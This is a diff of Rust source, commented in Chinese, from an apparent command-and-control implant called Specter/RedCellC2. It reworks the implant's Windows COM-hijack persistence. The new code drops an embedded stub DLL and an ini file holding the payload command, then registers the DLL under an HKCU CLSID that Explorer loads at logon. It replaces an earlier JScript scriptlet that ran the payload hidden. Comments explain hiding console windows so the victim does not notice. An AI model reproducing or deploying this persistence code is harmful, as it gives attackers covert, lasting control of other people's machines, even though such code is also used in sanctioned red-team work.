@@ -78,20 +78,24 @@ const SPECTER_SERVICE_DISPLAY_NAME: &str = "Red Cell";
 /// Explorer 在用户登录后会创建该对象，因此 HKCU 下的同名 CLSID 覆盖会在登录后生效。
 const COM_HIJACK_CLSID: &str = "{42aedc87-2188-41fd-b9a3-0c966feabec1}";
 
-/// scriptlet 文件 `<registration classid>` 用的类 id；与被劫持的 CLSID 故意不同，
-/// 避免 scriptlet 自注册时改写同一个键，导致删除时连自己一起清掉。
-const COM_SCRIPTLET_CLASS_ID: &str = "{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}";
+/// 嵌进 Specter 的 COM stub DLL：编译一次、永久携带，操作员不需要编任何东西。
+/// 源在 `agent/specter/com-stub`，产物拷到 `agent/specter/assets/com_stub.dll`。
+/// 它只做两件事：从 `com_stub.ini` 拉起载荷、把 COM 调用转发给系统原实现。
+pub(super) const COM_STUB_DLL_BYTES: &[u8] = include_bytes!("../../assets/com_stub.dll");
 
-/// Windows 自带 scriptlet COM 宿主的相对路径：它按 `ScriptletURL` 加载 `.sct`，
-/// 这样不用编译 DLL 也能让 COM 劫持真正执行命令。
-const SCROBJ_DLL_RELATIVE_PATH: &str = "System32\\scrobj.dll";
+/// stub DLL 落盘文件名。`InprocServer32` 只能指向 DLL，这是 COM 规范，不能改成 exe。
+pub(super) const COM_STUB_DLL_FILE_NAME: &str = "com_stub.dll";
+
+/// stub 读取的配置文件：第一行非注释内容是完整载荷命令行。
+pub(super) const COM_STUB_INI_FILE_NAME: &str = "com_stub.ini";
 
 /// 启动外部命令时不弹黑窗的进程创建标志（Win32 Process Creation Flags 的 `CREATE_NO_WINDOW`）。
 /// 不设置的话 schtasks.exe 会闪一下控制台，等于告诉用户「有人在本机动手」。
 #[cfg(windows)]
 const CREATE_NO_WINDOW: u32 = 0x0800_0000;
 
-/// `.sct` 脚本文件名：落盘在用户本地目录，COM 劫持写入的 `ScriptletURL` 指向它。
+/// 历史 `.sct` 文件名：旧版把 COM 劫持指到 scriptlet，现已改走 stub DLL，
+/// 该常量只用于卸载时清理老机器上的残留文件。
 #[cfg(any(windows, test))]
 pub(super) const SPECTER_COM_SCRIPTLET_FILE_NAME: &str = "RedCellC2.sct";
 
@@ -114,9 +118,15 @@ struct PersistPaths {
     registry_run_value: PathBuf,
     startup_script: PathBuf,
     powershell_profile: PathBuf,
-    /// 被劫持 CLSID 的 `ScriptletURL` 指向的 `.sct` 文件位置（HKCU 生效，故放用户目录）。
+    /// 历史 `.sct` 残留位置：只为卸载时清理旧版本，不再写入。
     #[cfg(any(windows, test))]
     com_scriptlet: PathBuf,
+    /// COM 劫持用的 stub DLL（注册表 `InprocServer32` 指向它）。
+    #[cfg(any(windows, test))]
+    com_stub_dll: PathBuf,
+    /// stub 读取的配置：第一行是完整载荷命令行。
+    #[cfg(any(windows, test))]
+    com_stub_ini: PathBuf,
     /// 以下三个 stub 路径只服务测试替身，生产构建不会创建这些文件。
     #[cfg(test)]
     scheduled_task_stub: PathBuf,
@@ -398,6 +408,10 @@ fn persist_paths() -> Result<PersistPaths, String> {
             powershell_profile,
             #[cfg(any(windows, test))]
             com_scriptlet: data_dir.join(SPECTER_COM_SCRIPTLET_FILE_NAME),
+            #[cfg(any(windows, test))]
+            com_stub_dll: data_dir.join(COM_STUB_DLL_FILE_NAME),
+            #[cfg(any(windows, test))]
+            com_stub_ini: data_dir.join(COM_STUB_INI_FILE_NAME),
             #[cfg(test)]
             scheduled_task_stub: data_dir.join("schtasks.stub"),
             #[cfg(test)]
@@ -956,80 +970,64 @@ pub(super) fn persist_com_hijack(op: PhantomPersistOp, command: &str) -> Result<
     }
 }
 
-/// `.sct` 里嵌的是 JScript 字符串，反斜杠和双引号必须转义，否则脚本语法错误。
-fn escape_js_string(input: &str) -> String {
-    let mut out = String::with_capacity(input.len());
-    for ch in input.chars() {
-        match ch {
-            '\\' => out.push_str("\\\\"),
-            '"' => out.push_str("\\\""),
-            '\n' => out.push_str("\\n"),
-            '\r' => out.push_str("\\r"),
-            _ => out.push(ch),
-        }
+/// `com_stub.ini` 内容：一行注释 + 一行完整载荷命令行。
+/// 要求绝对路径：Explorer 的工作目录不可控，相对路径会找不到文件。
+fn com_stub_ini_contents(command: &str) -> Result<String, String> {
+    // 命令行可以带参数，但可执行文件本体必须是绝对路径。
+    let program = command.split_whitespace().next().unwrap_or("");
+    if !Path::new(program).is_absolute() {
+        return Err(format!("COM hijack stub requires an absolute payload path, got `{command}`"));
     }
-    out
+    Ok(format!("# RedCellC2 COM stub：第一行非注释内容会被当命令行启动\n{command}\n"))
 }
 
-/// 生成 scriptlet XML：先自注册一个类 id，再用 WScript.Shell 拉起命令。
-/// 这样 COM 劫持能复用系统自带 `scrobj.dll`，不需要额外编译 DLL。
-fn com_scriptlet_contents(command: &str) -> String {
-    let class_id = COM_SCRIPTLET_CLASS_ID.trim_start_matches('{').trim_end_matches('}');
-    format!(
-        "<?xml version=\"1.0\"?>\n\
-<scriptlet>\n\
-<registration description=\"RedCellC2\" progid=\"RedCellC2.Component\" version=\"1.00\" classid=\"{{{class_id}}}\">\n\
-</registration>\n\
-<script language=\"JScript\">\n\
-var shell = new ActiveXObject(\"WScript.Shell\");\n\
-shell.Run(\"{command}\", 0, false);\n\
-</script>\n\
-</scriptlet>\n",
-        command = escape_js_string(command),
-    )
-}
-
-/// 注册表里的 `ScriptletURL` 必须是 `file:///C:/...` 形式的 URL，不能直接塞 Windows 路径。
-fn path_to_file_url(path: &Path) -> String {
-    let text = path.to_string_lossy().replace('\\', "/");
-    format!("file:///{}", text.trim_start_matches('/'))
-}
-
-/// 测试替身：只写 stub 记录 + 真写 `.sct` 到临时目录，绝不碰真实注册表。
+/// 测试替身：把 stub DLL / ini / 记录文件写进临时目录，绝不碰真实注册表。
 #[cfg(any(test, not(windows)))]
 fn persist_com_hijack_stub(
-    stub_path: &Path,
+    stub_record_path: &Path,
+    dll_path: &Path,
+    ini_path: &Path,
     scriptlet_path: &Path,
     op: PhantomPersistOp,
     command: &str,
 ) -> Result<String, String> {
     match op {
         PhantomPersistOp::Install => {
-            write_text_file(scriptlet_path, &com_scriptlet_contents(command))?;
+            let ini_contents = com_stub_ini_contents(command)?;
+            if let Some(parent) = dll_path.parent() {
+                std::fs::create_dir_all(parent)
+                    .map_err(|e| format!("create {}: {e}", parent.display()))?;
+            }
+            std::fs::write(dll_path, COM_STUB_DLL_BYTES)
+                .map_err(|e| format!("write {}: {e}", dll_path.display()))?;
+            write_text_file(ini_path, &ini_contents)?;
             let record = format!(
                 "CLSID={COM_HIJACK_CLSID}\n\
-InprocServer32={SCROBJ_DLL_RELATIVE_PATH}\n\
-ThreadingModel=Both\n\
-ScriptletURL={}",
-                path_to_file_url(scriptlet_path)
+InprocServer32={}\n\
+ThreadingModel=Both",
+                dll_path.display()
             );
-            write_text_file(stub_path, &record)?;
-            Ok(format!("COM hijack persistence installed (stub) at {}", stub_path.display()))
+            write_text_file(stub_record_path, &record)?;
+            Ok(format!("COM hijack persistence installed (stub) -> {}", dll_path.display()))
         }
         PhantomPersistOp::Remove => {
-            let had_scriptlet = scriptlet_path.exists();
-            if had_scriptlet {
-                std::fs::remove_file(scriptlet_path)
-                    .map_err(|e| format!("remove {}: {e}", scriptlet_path.display()))?;
+            let mut removed_any = false;
+            for path in [dll_path, ini_path, scriptlet_path] {
+                if path.exists() {
+                    std::fs::remove_file(path)
+                        .map_err(|e| format!("remove {}: {e}", path.display()))?;
+                    removed_any = true;
+                }
             }
-            if stub_path.exists() {
-                std::fs::remove_file(stub_path)
-                    .map_err(|e| format!("remove {}: {e}", stub_path.display()))?;
+            if stub_record_path.exists() {
+                std::fs::remove_file(stub_record_path)
+                    .map_err(|e| format!("remove {}: {e}", stub_record_path.display()))?;
+                removed_any = true;
             }
-            if had_scriptlet {
-                Ok(format!("COM hijack persistence removed from {}", stub_path.display()))
+            if removed_any {
+                Ok(format!("COM hijack persistence removed from {}", stub_record_path.display()))
             } else {
-                Ok(format!("COM hijack persistence not found at {}", stub_path.display()))
+                Ok(format!("COM hijack persistence not found at {}", stub_record_path.display()))
             }
         }
     }
@@ -1115,7 +1113,14 @@ fn remove_registry_tree(
 fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String, String> {
     #[cfg(test)]
     if let Some(paths) = test_persist_paths_override() {
-        return persist_com_hijack_stub(&paths.com_hijack_stub, &paths.com_scriptlet, op, command);
+        return persist_com_hijack_stub(
+            &paths.com_hijack_stub,
+            &paths.com_stub_dll,
+            &paths.com_stub_ini,
+            &paths.com_scriptlet,
+            op,
+            command,
+        );
     }
 
     use windows_sys::Win32::System::Registry::HKEY_CURRENT_USER;
@@ -1125,36 +1130,44 @@ fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String
 
     match op {
         PhantomPersistOp::Install => {
-            write_text_file(&paths.com_scriptlet, &com_scriptlet_contents(command))?;
+            // 先清旧键：兼容历史写 `ScriptletURL` 的 .sct 形态，保证重复安装幂等。
+            let _ = remove_registry_tree(HKEY_CURRENT_USER, &clsid_key)?;
+            let ini_contents = com_stub_ini_contents(command)?;
+            if let Some(parent) = paths.com_stub_dll.parent() {
+                std::fs::create_dir_all(parent)
+                    .map_err(|e| format!("create {}: {e}", parent.display()))?;
+            }
+            std::fs::write(&paths.com_stub_dll, COM_STUB_DLL_BYTES)
+                .map_err(|e| format!("write {}: {e}", paths.com_stub_dll.display()))?;
+            write_text_file(&paths.com_stub_ini, &ini_contents)?;
 
-            // InprocServer32 指向系统自带的 scriptlet 宿主，ThreadingModel=Both 让 Explorer
-            // 在任意套间都能实例化；真正的命令写在 .sct 里，因此不必编译 DLL。
+            // InprocServer32 只能指向 DLL；stub 自己再按 ini 拉起载荷。
+            // ThreadingModel=Both 让 Explorer 在任意套间都能实例化这个类。
             let inproc_key = format!("{clsid_key}\\InprocServer32");
-            let system_root =
-                std::env::var("SystemRoot").unwrap_or_else(|_| "C:\\Windows".to_string());
-            let scrobj_dll = format!("{system_root}\\{SCROBJ_DLL_RELATIVE_PATH}");
-            write_registry_string(HKEY_CURRENT_USER, &inproc_key, None, &scrobj_dll)?;
-            write_registry_string(HKEY_CURRENT_USER, &inproc_key, Some("ThreadingModel"), "Both")?;
             write_registry_string(
                 HKEY_CURRENT_USER,
-                &clsid_key,
-                Some("ScriptletURL"),
-                &path_to_file_url(&paths.com_scriptlet),
+                &inproc_key,
+                None,
+                &paths.com_stub_dll.to_string_lossy(),
             )?;
+            write_registry_string(HKEY_CURRENT_USER, &inproc_key, Some("ThreadingModel"), "Both")?;
 
             Ok(format!(
                 "COM hijack persistence installed at HKCU\\{clsid_key} -> {}",
-                paths.com_scriptlet.display()
+                paths.com_stub_dll.display()
             ))
         }
         PhantomPersistOp::Remove => {
             let removed = remove_registry_tree(HKEY_CURRENT_USER, &clsid_key)?;
-            let had_scriptlet = paths.com_scriptlet.exists();
-            if had_scriptlet {
-                std::fs::remove_file(&paths.com_scriptlet)
-                    .map_err(|e| format!("remove {}: {e}", paths.com_scriptlet.display()))?;
+            let mut removed_files = false;
+            for path in [&paths.com_stub_dll, &paths.com_stub_ini, &paths.com_scriptlet] {
+                if path.exists() {
+                    std::fs::remove_file(path)
+                        .map_err(|e| format!("remove {}: {e}", path.display()))?;
+                    removed_files = true;
+                }
             }
-            if removed || had_scriptlet {
+            if removed || removed_files {
                 Ok(format!("COM hijack persistence removed from HKCU\\{clsid_key}"))
             } else {
                 Ok(format!("COM hijack persistence not found at HKCU\\{clsid_key}"))
@@ -1167,7 +1180,14 @@ fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String
 fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String, String> {
     #[cfg(test)]
     if let Some(paths) = test_persist_paths_override() {
-        return persist_com_hijack_stub(&paths.com_hijack_stub, &paths.com_scriptlet, op, command);
+        return persist_com_hijack_stub(
+            &paths.com_hijack_stub,
+            &paths.com_stub_dll,
+            &paths.com_stub_ini,
+            &paths.com_scriptlet,
+            op,
+            command,
+        );
     }
     let _ = (op, command);
     Err("CommandPersist is only available on Windows builds".to_string())
@@ -1213,6 +1233,8 @@ impl TestPersistGuard {
             startup_script: base.join("startup").join(SPECTER_STARTUP_FILE_NAME),
             powershell_profile: base.join("powershell").join("Microsoft.PowerShell_profile.ps1"),
             com_scriptlet: base.join("com").join(SPECTER_COM_SCRIPTLET_FILE_NAME),
+            com_stub_dll: base.join("com").join(COM_STUB_DLL_FILE_NAME),
+            com_stub_ini: base.join("com").join(COM_STUB_INI_FILE_NAME),
             scheduled_task_stub: base.join("schtasks.stub"),
             service_stub: base.join("service.stub"),
             com_hijack_stub: base.join("com_hijack.stub"),
